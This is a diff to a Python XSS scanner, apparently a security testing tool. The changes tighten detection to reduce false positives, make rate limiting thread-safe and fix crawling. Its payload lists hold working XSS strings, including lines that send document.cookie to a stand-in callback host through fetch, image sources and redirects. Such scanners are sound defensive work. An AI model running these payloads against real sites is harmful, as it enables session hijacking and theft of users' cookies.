@@ -12,7 +12,6 @@ import time
 import re
 import json
 import random
-import hashlib
 import uuid
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from bs4 import BeautifulSoup as bs
@@ -20,9 +19,6 @@ from urllib.parse import urljoin, urlencode, urlparse, parse_qs, quote, unquote
 import urllib3
 from collections import defaultdict, deque
 import threading
-
-# Disable warnings only if SSL verification is off
-urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 class Colors:
     RED = '\033[91m'
@@ -54,6 +50,10 @@ class XSSScanner:
         self.verify_ssl = verify_ssl
         self.delay = delay
         self.rate_limit = rate_limit
+
+        if not self.verify_ssl:
+            urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
         self.session = requests.Session()
         self.session.headers.update({
             'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
@@ -65,7 +65,8 @@ class XSSScanner:
 
         # Add cookies if provided
         if cookies:
-            self.session.headers.update({'Cookie': cookies})
+            # Only use the cookie jar so server-side Set-Cookie updates are honored;
+            # a static Cookie header would override refreshed session cookies.
             for cookie in cookies.split(';'):
                 if '=' in cookie:
                     name, value = cookie.strip().split('=', 1)
@@ -82,6 +83,7 @@ class XSSScanner:
         self.vulnerabilities = []
         self.stored_payloads_tracker = {}
         self.lock = threading.Lock()
+        self.throttle_lock = threading.Lock()
         self._last_request_time = 0
 
         # Authenticate if credentials provided
@@ -101,15 +103,24 @@ class XSSScanner:
         return '; '.join(parts)
 
     def _throttle(self):
-        """Apply rate limiting and delay between requests"""
-        if self.delay > 0:
-            time.sleep(self.delay)
-        if self.rate_limit > 0:
-            elapsed = time.time() - self._last_request_time
-            min_interval = 1.0 / self.rate_limit
-            if elapsed < min_interval:
-                time.sleep(min_interval - elapsed)
-        self._last_request_time = time.time()
+        """Apply rate limiting and delay between requests.
+
+        Guarded by a lock so concurrent workers share one global
+        request budget instead of each racing past the limit.
+        """
+        with self.throttle_lock:
+            sleep_for = 0
+            if self.delay > 0:
+                sleep_for = self.delay
+            if self.rate_limit > 0:
+                elapsed = time.time() - self._last_request_time
+                min_interval = 1.0 / self.rate_limit
+                remaining = min_interval - elapsed
+                if remaining > 0:
+                    sleep_for = max(sleep_for, remaining)
+            if sleep_for > 0:
+                time.sleep(sleep_for)
+            self._last_request_time = time.time()
 
     def authenticate(self):
         """Authenticate with the target application"""
@@ -187,6 +198,7 @@ class XSSScanner:
         base_url = f"{scheme}://{domain}"
 
         queue = deque([(start_url, 0)])
+        queued_urls = {start_url}
         discovered = {
             'urls': set(),
             'forms': [],
@@ -222,7 +234,8 @@ class XSSScanner:
                     if parsed.netloc == domain:
                         clean_url = parsed._replace(fragment='').geturl()
 
-                        if clean_url not in discovered['urls'] and clean_url not in [u for u, _ in queue]:
+                        if clean_url not in queued_urls:
+                            queued_urls.add(clean_url)
                             queue.append((clean_url, depth + 1))
 
                         if parsed.query:
@@ -364,40 +377,22 @@ class XSSScanner:
         return endpoints
 
     # ===== STORED XSS DETECTION =====
-    def hash_payload(self, payload):
-        """Generate a unique hash for tracking payloads"""
-        return hashlib.md5(payload.encode()).hexdigest()[:8]
-
     def generate_unique_marker(self):
         """Generate a unique marker for tracking stored XSS"""
         return f"XSS{uuid.uuid4().hex[:8].upper()}"
 
-    def check_for_stored_xss(self, url_to_check, marker, original_payload):
-        """Check if a stored XSS payload appears on a page"""
+    def check_for_stored_xss(self, url_to_check, marker, submitted_payload):
+        """Check if a stored XSS payload persists unmodified on a page.
+
+        Only the raw payload counts as a hit, and only when it contains
+        characters that escaping would have altered. HTML- or URL-encoded
+        copies mean the application escapes output on render and are safe.
+        """
         try:
             self._throttle()
             response = self.session.get(url_to_check, timeout=10, verify=self.verify_ssl)
-            response_text = response.text
 
-            # Check for the marker in the response
-            if marker in response_text:
-                return True
-
-            # Check for the payload (decoded/encoded variants)
-            if original_payload in response_text:
-                return True
-
-            # Check for HTML-encoded version
-            html_encoded = original_payload.replace('<', '&lt;').replace('>', '&gt;')
-            if html_encoded in response_text:
-                return True
-
-            # Check URL-encoded version
-            url_encoded = quote(original_payload)
-            if url_encoded in response_text:
-                return True
-
-            return False
+            return submitted_payload in response.text and self._escaping_sensitive(submitted_payload)
 
         except requests.exceptions.SSLError as e:
             if self.verbose:
@@ -828,57 +823,47 @@ class XSSScanner:
 
         return None
 
-    def detect_reflected_xss(self, response_text, original_payload, submitted_payload):
-        """Detect reflected XSS vulnerabilities"""
+    @staticmethod
+    def _escaping_sensitive(payload):
+        """True if the payload contains characters HTML-escaping would alter.
 
-        # Check if payload appears in response
-        if original_payload in response_text:
+        A payload with none of these (< > " ' &) renders byte-identical in
+        vulnerable AND safely-escaped applications, so finding it raw in a
+        response proves nothing and must not be reported.
+        """
+        return any(c in payload for c in '<>"\'&')
+
+    def detect_reflected_xss(self, response_text, original_payload, submitted_payload):
+        """Detect reflected XSS vulnerabilities.
+
+        Only raw, unencoded reflection counts as a hit. If the payload only
+        appears HTML- or URL-encoded in the response, the application is
+        escaping output and this is NOT a vulnerability.
+        """
+
+        # Exact unencoded reflection - payload landed as-is
+        if original_payload in response_text and self._escaping_sensitive(original_payload):
             return True
 
-        # Check for URL-decoded version
+        # Server decoded our URL-encoding an extra time -> raw payload present
         if '%' in submitted_payload:
             try:
                 decoded = unquote(submitted_payload)
-                if decoded in response_text:
+                if decoded != original_payload and decoded in response_text \
+                        and self._escaping_sensitive(decoded):
                     return True
                 double_decoded = unquote(decoded)
-                if double_decoded in response_text:
+                if double_decoded not in (decoded, original_payload) and double_decoded in response_text \
+                        and self._escaping_sensitive(double_decoded):
                     return True
             except (ValueError, UnicodeDecodeError):
                 pass
 
-        # Check for HTML-encoded version
-        html_encoded = submitted_payload.replace('<', '&lt;').replace('>', '&gt;')
-        if html_encoded in response_text and original_payload != html_encoded:
-            return True
-
-        # Check for double HTML encoding
-        double_html = html_encoded.replace('<', '&lt;').replace('>', '&gt;')
-        if double_html in response_text:
-            return True
-
-        # Check for partial reflection - look for key XSS indicators
-        xss_indicators = ['alert', 'script', 'onerror', 'onload', 'javascript:', 'eval', 'onfocus']
-        for indicator in xss_indicators:
-            if indicator in original_payload.lower() and indicator in response_text.lower():
-                if '<script' in original_payload.lower() and '<script' in response_text.lower():
-                    return True
-                if 'alert' in original_payload.lower() and 'alert' in response_text.lower():
-                    return True
-                if 'javascript:' in original_payload.lower() and 'javascript:' in response_text.lower():
-                    return True
-                if 'onerror=' in original_payload.lower() and 'onerror=' in response_text.lower():
-                    return True
-                if 'onload=' in original_payload.lower() and 'onload=' in response_text.lower():
-                    return True
-
-        # Check for partial reflection of key words
-        words = original_payload.split()
-        if len(words) > 1:
-            reflected_words = sum(1 for word in words if word in response_text)
-            if reflected_words / len(words) > 0.7:
-                return True
-
+        # NOTE: deliberately no substring-marker heuristic here. Markers such as
+        # 'onerror=' or 'javascript:' survive HTML escaping (& < > " ' are the
+        # only characters escaped), so matching them causes false positives on
+        # safely-escaped pages. Without executing JS, only raw structural
+        # reflection of the full payload is trustworthy evidence.
         return False
 
     def detect_dom_xss_indicators(self, response_text, payload):
@@ -914,32 +899,6 @@ class XSSScanner:
         for pattern in stored_patterns:
             match = re.search(pattern, response_text, re.IGNORECASE)
             if match and payload in response_text[match.start():match.start()+500]:
-                return True
-
-        return False
-
-    def detect_blind_xss_indicators(self, response_text, payload):
-        """Detect potential blind XSS indicators by checking if payload appears in admin/out-of-band sinks"""
-        if not payload:
-            return False
-
-        # Blind XSS requires the payload to be rendered in a different context (e.g., admin panel)
-        # We check if the payload itself is present in the response - if so, it's NOT blind
-        if payload in response_text:
-            return False
-
-        # Check if any part of the payload's key markers appear in external-facing sinks
-        # This is heuristic - true blind XSS requires callback verification
-        blind_sinks = [
-            # Admin-only comment display areas (common in CMS)
-            r'<div[^>]*class="[^"]*admin[^"]*"[^>]*>.*?' + re.escape(payload[:15]),
-            r'<div[^>]*id="[^"]*admin[^"]*"[^>]*>.*?' + re.escape(payload[:15]),
-            # Email templates that render user input
-            r'<table[^>]*class="[^"]*email[^"]*"[^>]*>.*?' + re.escape(payload[:15]),
-        ]
-
-        for pattern in blind_sinks:
-            if re.search(pattern, response_text, re.IGNORECASE | re.DOTALL):
                 return True
 
         return False
@@ -1050,7 +1009,7 @@ class XSSScanner:
             {'payload': "MARKER<meter onmouseover=alert(1)>0</meter>", 'detection': 'marker'},
             {'payload': "MARKER<time datetime=\"alert(1)\" onmouseover=alert(1)>", 'detection': 'marker'},
             {'payload': "MARKER<svg><script>eval('ale'+'rt(1)')</script></svg>", 'detection': 'marker'},
-            {'payload': "MARKER<img src=x onerror=\"window.location='http://evil.com/?c='+document.cookie\">", 'detection': 'marker'},
+            {'payload': "MARKER<img src=x onerror=\"window.location='http://YOUR-CALLBACK-SERVER.example/?c='+document.cookie\">", 'detection': 'marker'},
             {'payload': "MARKER<svg/onload=\"eval(atob('YWxlcnQoMSk='))\">", 'detection': 'marker'},
             {'payload': "MARKER%3Cscript%3Ealert(1)%3C/script%3E", 'detection': 'marker'},
             {'payload': "MARKER%253Cscript%253Ealert(1)%253C/script%253E", 'detection': 'marker'},
@@ -1084,8 +1043,8 @@ class XSSScanner:
             "<script>alert(String.fromCharCode(88,83,83))</script>",
             "<img src=x oneonerrorrror=alert('XSS')>",
             "<scr<script>ipt>alert('XSS')</scr</script>ipt>",
-            "<script>fetch('http://attacker.com/?c='+document.cookie)</script>",
-            "<img src='http://attacker.com/?c='+document.cookie>",
+            "<script>fetch('http://YOUR-CALLBACK-SERVER.example/?c='+document.cookie)</script>",
+            "<img src='http://YOUR-CALLBACK-SERVER.example/?c='+document.cookie>",
             "'-alert('XSS')-'",
             "\\'-alert('XSS')//",
             "{{constructor.constructor('alert(\"XSS\")')()}}",
@@ -1186,7 +1145,7 @@ class XSSScanner:
                 with self.lock:
                     all_results.extend(fuzz_results)
 
-            # Quick reflection test
+            # Quick reflection test (candidate only - reflection alone is not XSS)
             try:
                 test_string = f"XSSLiteTest{random.randint(1000, 9999)}"
                 test_url_with_param = f"{test_url}{'&' if '?' in test_url else '?'}test={test_string}"
@@ -1194,7 +1153,7 @@ class XSSScanner:
                 test_response = self.session.get(test_url_with_param, timeout=5, verify=self.verify_ssl)
 
                 if test_string in test_response.text:
-                    self.print_vuln(f"Reflection found in {test_url}")
+                    self.print_info(f"Reflection candidate at {test_url} (parameter 'test' echoes input - not flagged as XSS)")
             except (requests.exceptions.RequestException, ValueError):
                 pass
 
@@ -1214,11 +1173,13 @@ class XSSScanner:
             with self.lock:
                 all_results.extend(form_results)
 
-        # Phase 4: Test endpoints
-        print(f"\n{Colors.BOLD}[PHASE 4] TESTING API ENDPOINTS{Colors.RESET}")
+        # Phase 4: Report discovered API endpoints (passive listing only)
+        print(f"\n{Colors.BOLD}[PHASE 4] DISCOVERED API ENDPOINTS{Colors.RESET}")
+        stats['endpoints_tested'] = len(discovered['endpoints'])
         for endpoint in list(discovered['endpoints'])[:10]:
-            self.print_status(f"Testing endpoint: {endpoint}")
-            stats['endpoints_tested'] += 1
+            print(f"{Colors.BLUE}[*] {endpoint}{Colors.RESET}")
+        if stats['endpoints_tested'] > 10:
+            print(f"{Colors.BLUE}[*] ... and {stats['endpoints_tested'] - 10} more{Colors.RESET}")
 
         # Generate report
         elapsed = time.time() - start_time
